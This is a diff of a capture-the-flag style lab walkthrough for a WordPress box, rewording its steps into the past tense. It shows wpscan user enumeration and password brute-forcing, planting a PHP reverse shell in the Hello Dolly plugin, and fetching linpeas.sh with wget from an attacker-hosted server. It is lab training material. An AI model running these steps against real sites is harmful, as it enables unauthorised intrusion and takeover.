@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.149.239
@@ -54,7 +54,7 @@ wpscan --url http://192.168.149.239 -e u,ap --plugins-detection aggressive --for
 
 Four users were discovered: `the cold in person`, `philip`, `c0ldd`, and `hugo`.
 
-Perform password cracking using `wpscan` against the discovered usernames:
+Performed password cracking using `wpscan` against the discovered usernames:
 
 ```
 wpscan --url http://192.168.149.239 -e u --passwords /usr/share/wordlists/rockyou.txt
@@ -70,7 +70,7 @@ Explore the WordPress admin panel at `http://192.168.149.239/wp-admin/users.php`
 
 Explore the plugins page at `http://192.168.149.239/wp-admin/plugins.php`. Two plugins are installed: Akismet and Hello Dolly.
 
-Search for exploits against the Hello Dolly plugin:
+Searched for exploits against the Hello Dolly plugin:
 
 ```
 searchsploit hello dolly
@@ -80,7 +80,7 @@ Shellcodes: No Results
 
 No known exploits were found. Replace the PHP code in the Hello Dolly plugin with a PHP reverse shell.
 
-Browse to `http://192.168.149.239/wp-content/plugins/hello-dolly/hello.php` to trigger the reverse shell, caught with `penelope`:
+Browsed to `http://192.168.149.239/wp-content/plugins/hello-dolly/hello.php` to trigger the reverse shell, caught with `penelope`:
 
 ```
 www-data@lab-pg-ubuntu16-coldboxeasy-242-099:/$ whoami
@@ -103,7 +103,7 @@ The WordPress theme editor can be used to inject a PHP reverse shell into the th
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 python3 -m http.server 9001
@@ -118,7 +118,7 @@ www-data@lab-pg-ubuntu16-coldboxeasy-242-099:/tmp$ which wget
 www-data@lab-pg-ubuntu16-coldboxeasy-242-099:/tmp$ wget http://192.168.45.198:9001/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-ubuntu16-coldboxeasy-242-099:/tmp$ chmod +x linpeas.sh
